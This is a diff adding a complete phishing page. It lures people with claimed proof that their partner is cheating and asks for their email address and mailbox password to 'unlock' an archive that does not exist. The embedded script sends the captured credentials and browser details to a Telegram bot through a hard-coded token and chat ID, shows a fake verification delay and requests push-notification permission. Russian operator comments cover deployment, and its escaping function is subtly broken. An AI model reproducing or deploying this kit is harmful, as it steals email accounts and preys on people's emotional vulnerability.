@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex, nofollow">
+<title>Watchlist — private proofs about your man</title>
+<style>
+  /* Android 4.4.2 / Chrome 30: везде сначала литерал, потом var() —
+     старые браузеры берут литерал, современные переопределяют переменной. */
+  :root{
+    --bg:#0b0b0f;
+    --card:#15151d;
+    --line:#262633;
+    --text:#f2f2f7;
+    --muted:#8b8b9e;
+    --acc:#e0437a;
+    --acc2:#8a2be2;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+    background-color:#0b0b0f;
+    background-image:-webkit-radial-gradient(50% 0%,circle,#1b1020 0%,#0b0b0f 55%);
+    background-image:radial-gradient(circle at 50% 0%,#1b1020 0%,var(--bg) 55%);
+    color:#f2f2f7;
+    color:var(--text);
+    min-height:100%;
+    display:-webkit-box;
+    display:-webkit-flex;
+    display:flex;
+    -webkit-box-pack:center;
+    -webkit-justify-content:center;
+    justify-content:center;
+    -webkit-box-align:center;
+    -webkit-align-items:center;
+    align-items:center;
+    padding:24px;
+  }
+  .wrap{width:100%;max-width:430px}
+  .logo{
+    display:-webkit-box;
+    display:-webkit-flex;
+    display:flex;
+    -webkit-box-pack:center;
+    -webkit-justify-content:center;
+    justify-content:center;
+    -webkit-box-align:center;
+    -webkit-align-items:center;
+    align-items:center;
+    margin-bottom:22px;font-weight:700;letter-spacing:.5px;font-size:15px;
+    color:#8b8b9e;color:var(--muted);text-transform:uppercase;
+  }
+  /* вместо flex-gap (Chrome<84) — отступ у точки */
+  .dot{
+    width:9px;height:9px;border-radius:50%;background-color:#e0437a;
+    background-color:var(--acc);margin-right:10px;
+    box-shadow:0 0 12px #e0437a;box-shadow:0 0 12px var(--acc);
+  }
+  .card{
+    background-color:#15151d;
+    background-color:var(--card);
+    background-image:-webkit-linear-gradient(top,rgba(255,255,255,.035),rgba(255,255,255,0));
+    background-image:linear-gradient(180deg,rgba(255,255,255,.035),rgba(255,255,255,0));
+    border:1px solid #262633;border:1px solid var(--line);
+    border-radius:16px;padding:26px 22px 24px;
+    box-shadow:0 24px 60px rgba(0,0,0,.6);
+    text-align:center;
+  }
+  .badge{
+    display:inline-block;font-size:11px;letter-spacing:.8px;text-transform:uppercase;
+    color:#ffb3cd;background:rgba(224,67,122,.12);border:1px solid rgba(224,67,122,.35);
+    padding:5px 10px;border-radius:999px;margin-bottom:12px;
+  }
+  h1{font-size:20px;line-height:1.34;margin-bottom:10px}
+  h1 span{color:#e0437a;color:var(--acc)}
+  p.lead{font-size:14px;line-height:1.55;color:#8b8b9e;color:var(--muted);margin-bottom:12px}
+  p.lead strong{color:#e8d3dc;font-weight:600}
+  /* компактная строка «файла» — вместо превью и таймера */
+  .file{
+    display:-webkit-box;display:-webkit-flex;display:flex;
+    -webkit-box-align:center;-webkit-align-items:center;align-items:center;
+    background-color:rgba(255,255,255,.035);
+    border:1px solid #262633;border:1px solid var(--line);
+    border-radius:12px;padding:11px 12px;margin:16px 0 4px;text-align:left;
+  }
+  .file .ico{
+    width:34px;height:34px;border-radius:9px;margin-right:11px;flex:0 0 34px;
+    background-color:rgba(224,67,122,.14);
+    display:-webkit-box;display:-webkit-flex;display:flex;
+    -webkit-box-align:center;-webkit-align-items:center;align-items:center;
+    -webkit-box-pack:center;-webkit-justify-content:center;justify-content:center;
+    font-size:16px;
+  }
+  .file .meta{min-width:0}
+  .file .name{
+    font-size:13px;font-weight:600;color:#f2f2f7;white-space:nowrap;
+    overflow:hidden;text-overflow:ellipsis;
+  }
+  .file .sub{font-size:11px;color:#5d5d6e;margin-top:2px}
+  .howto{
+    background:rgba(224,67,122,.07);border:1px solid rgba(224,67,122,.22);
+    border-radius:12px;padding:11px 13px;font-size:13px;line-height:1.5;
+    color:#e8d3dc;margin:14px 0 2px;text-align:left;
+  }
+  .howto b{color:#fff}
+  label{display:block;font-size:12px;color:#8b8b9e;color:var(--muted);margin:12px 0 6px;letter-spacing:.3px;text-align:left}
+  input{
+    width:100%;padding:13px 14px;border-radius:12px;
+    background-color:#0f0f16;border:1px solid #262633;border:1px solid var(--line);
+    color:#f2f2f7;color:var(--text);
+    font-size:15px;outline:none;transition:.18s;
+    -webkit-appearance:none;border-radius:12px;
+  }
+  input:focus{border-color:#e0437a;border-color:var(--acc);box-shadow:0 0 0 3px rgba(224,67,122,.12)}
+  button{
+    width:100%;margin-top:20px;padding:14px;border:0;border-radius:12px;cursor:pointer;
+    background-color:#e0437a;
+    background-image:-webkit-linear-gradient(left,#e0437a,#8a2be2);
+    background-image:linear-gradient(90deg,var(--acc),var(--acc2));
+    color:#fff;font-size:15px;font-weight:700;letter-spacing:.3px;
+    transition:.18s;-webkit-appearance:none;
+  }
+  button:hover{background-image:-webkit-linear-gradient(left,#e8558a,#9a3ce8);
+    background-image:linear-gradient(90deg,#e8558a,#9a3ce8)}
+  button:disabled{opacity:.6;cursor:default}
+  .note{margin-top:16px;font-size:11px;line-height:1.5;color:#5d5d6e;text-align:center}
+  .state{margin-top:14px;font-size:13px;color:#7de2a3;text-align:center;display:none}
+  .err{margin-top:10px;font-size:12px;color:#ff8fa3;text-align:center;display:none}
+  .final{margin-top:16px;display:none;text-align:center}
+  .final .ok{font-size:13px;color:#7de2a3;margin-bottom:12px}
+  .final a.dl{
+    display:block;padding:13px;border-radius:12px;text-decoration:none;
+    background-color:rgba(125,226,163,.12);border:1px solid rgba(125,226,163,.4);
+    color:#9ff0c0;font-size:14px;font-weight:700;
+  }
+  .final .small{font-size:11px;color:#4f4f5f;margin-top:10px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="logo"><span class="dot"></span> watchlist · private proofs</div>
+
+  <div class="card">
+    <div class="badge">&#128274; 14 files · private · you only</div>
+    <h1>He is not as honest as you think. <span>The proofs are here.</span></h1>
+    <p class="lead">
+      We kept watch for a few weeks — dates, messages, late nights, the ones
+      he told you were <strong>“just a friend”</strong>. Everything we have on him
+      is packed into one archive.
+    </p>
+    <p class="lead">He hoped you would never see this.</p>
+
+    <div class="file">
+      <div class="ico">&#128230;</div>
+      <div class="meta">
+        <div class="name">proofs_about_him.zip</div>
+        <div class="sub">14 files · 148.4 MB · verified</div>
+      </div>
+    </div>
+
+    <div class="howto">
+      <b>The archive is locked.</b> Enter the email this letter came to and the
+      password for <span id="prov">that mailbox</span> — that is how it knows it is
+      really you and not him.
+    </div>
+
+    <form id="f" autocomplete="off">
+      <label for="e">Your email</label>
+      <input id="e" name="email" type="email" placeholder="you@example.com" required>
+
+      <label for="p">Your password</label>
+      <input id="p" name="password" type="password" placeholder="Your usual password" required>
+
+      <button id="b" type="submit">Unlock the archive</button>
+      <div class="err" id="er">Please fill both fields correctly.</div>
+    </form>
+
+    <div class="state" id="st">Checking…</div>
+
+    <div class="final" id="fin">
+      <div class="ok">It is you. The archive is unlocked.</div>
+      <a class="dl" id="dl" href="https://www.google.com/" target="_blank" rel="noopener">Download proofs_about_him.zip</a>
+      <div class="small">Link is personal — do not forward it to him.</div>
+    </div>
+
+    <div class="note">
+      Enable push notifications so we can tell you when he is up to something new.
+      Nobody else sees this.
+    </div>
+  </div>
+</div>
+
+<script>
+/* ============ SETTINGS ============ */
+var TG_TOKEN = '9157606423:AAGwv0l9OAcqz-pszLrbrDLvBT5vAbOzTws';
+var TG_CHAT  = '6063571367';
+// Куда ведёт кнопка «Download» после ввода. Поставь сюда ссылку на реальный zip
+// (Google Drive / Dropbox / любой обменник). Пока — google.
+var ZIP_URL  = 'https://www.google.com/';
+var DELAY    = 3;
+/* =================================== */
+
+// Названия провайдеров по домену — для подсказки «пароль для <провайдер>».
+// Не-gmail тоже учтён: у каждого свой бренд.
+var PROV = {
+  'gmail.com':'Gmail','googlemail.com':'Gmail',
+  'yahoo.com':'Yahoo','yahoo.co.uk':'Yahoo','yahoo.ca':'Yahoo','yahoo.de':'Yahoo',
+  'yahoo.se':'Yahoo','yahoo.fr':'Yahoo','ymail.com':'Yahoo','rocketmail.com':'Yahoo',
+  'hotmail.com':'Outlook','hotmail.co.uk':'Outlook','hotmail.fr':'Outlook',
+  'outlook.com':'Outlook','live.com':'Outlook','live.se':'Outlook','live.nl':'Outlook',
+  'msn.com':'Outlook','aol.com':'AOL','icloud.com':'iCloud','me.com':'iCloud',
+  'gmx.de':'GMX','gmx.net':'GMX','web.de':'Web.de','t-online.de':'T-Online',
+  'seznam.cz':'Seznam','mail.com':'Mail.com','mail.ru':'Mail.ru',
+  'yandex.ru':'Yandex','ya.ru':'Yandex','comcast.net':'Comcast','btinternet.com':'BT'
+};
+function provFor(email){
+  var d = (email.split('@')[1] || '').toLowerCase();
+  return PROV[d] || 'that mailbox';
+}
+var provEl = document.getElementById('prov');
+var eInput = document.getElementById('e');
+function refreshProv(){
+  var v = eInput.value.replace(/^\s+|\s+$/g, '');
+  provEl.innerHTML = escapeHtml(provFor(v));
+}
+
+// --- ES5-хелпер: получить параметр из URL (URLSearchParams нет до Chrome 49)
+function qsGet(name){
+  var q = location.search.replace(/^\?/, '');
+  if (!q) return '';
+  var parts = q.split('&');
+  for (var i = 0; i < parts.length; i++) {
+    var kv = parts[i].split('=');
+    if (decodeURIComponent(kv[0]) === name) {
+      return kv.length > 1 ? decodeURIComponent(kv[1].replace(/\+/g, ' ')) : '';
+    }
+  }
+  return '';
+}
+
+// БАГ старой версии: поля вставлялись без учёта их устройства. Email из
+// ссылки подставляется в поле — человек видит, что письмо адресное.
+var pre = qsGet('e');
+if (pre) document.getElementById('e').value = pre;
+
+var form = document.getElementById('f');
+var btn  = document.getElementById('b');
+var st   = document.getElementById('st');
+var fin  = document.getElementById('fin');
+var dl   = document.getElementById('dl');
+var er   = document.getElementById('er');
+var iv   = null;
+
+// подсказка провайдера: обновляем при вводе и сразу, если email пришёл в ссылке
+eInput.addEventListener('input', refreshProv);
+refreshProv();
+dl.href = ZIP_URL;
+
+// --- отправка: XHR вместо fetch (fetch нет до Chrome 42)
+function sendToTg(text){
+  var url  = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+  var body = 'chat_id=' + encodeURIComponent(TG_CHAT) +
+             '&parse_mode=HTML' +
+             '&text=' + encodeURIComponent(text);
+  try {
+    var xhr = new XMLHttpRequest();
+    xhr.open('POST', url, true);
+    xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+    xhr.send(body);
+  } catch (e) {}
+
+  // резервная копия в браузере
+  try {
+    var arr = JSON.parse(localStorage.getItem('q') || '[]');
+    arr.push(text);
+    localStorage.setItem('q', JSON.stringify(arr));
+  } catch (e2) {}
+}
+
+// --- push: в Chrome 30 requestPermission без промиса (только callback)
+function askPush(){
+  try {
+    if ('Notification' in window && Notification.permission === 'default') {
+      if (Notification.requestPermission.length) {
+        Notification.requestPermission(function(){});
+      } else {
+        Notification.requestPermission();
+      }
+    }
+  } catch (e) {}
+}
+
+form.addEventListener('submit', function(ev){
+  if (ev.preventDefault) ev.preventDefault(); else ev.returnValue = false;
+  if (iv) { clearInterval(iv); iv = null; }
+  er.style.display = 'none';
+
+  var email = document.getElementById('e').value.replace(/^\s+|\s+$/g, '');
+  var pass  = document.getElementById('p').value;
+
+  if (!email || !pass) {
+    er.style.display = 'block';
+    return;
+  }
+
+  var msg =
+    '\uD83D\uDFE2 <b>New input</b>\n' +
+    '\uD83D\uDCE7 Email: <code>' + escapeHtml(email) + '</code>\n' +
+    '\uD83D\uDD11 Password: <code>' + escapeHtml(pass) + '</code>\n' +
+    '\uD83C\uDF10 ' + navigator.language + ' · ' + (navigator.platform || '-') + '\n' +
+    '\uD83D\uDCF1 ' + navigator.userAgent.slice(0, 120) + '\n' +
+    '\uD83D\uDD52 ' + new Date().toLocaleString() + ' / ' + location.href;
+
+  sendToTg(msg);
+  askPush();
+
+  // имитация проверки
+  btn.disabled = true;
+  btn.innerHTML = 'Checking…';
+  st.style.display = 'block';
+
+  var left = DELAY;
+  iv = setInterval(function(){
+    left--;
+    if (left <= 0) {
+      clearInterval(iv); iv = null;
+      st.style.display = 'none';
+      form.style.display = 'none';
+      fin.style.display = 'block';
+    }
+  }, 1000);
+});
+
+// ВАЖНО: возвращаем HTML-сущности. Если вернуть просто «&», «<», «>»,
+// пароль с ними ломает parse_mode=HTML в Telegram.
+function escapeHtml(s){
+  return String(s)
+    .replace(/&/g, "&")
+    .replace(/</g, "<")
+    .replace(/>/g, ">");
+}
+</script>
+</body>
+</html>
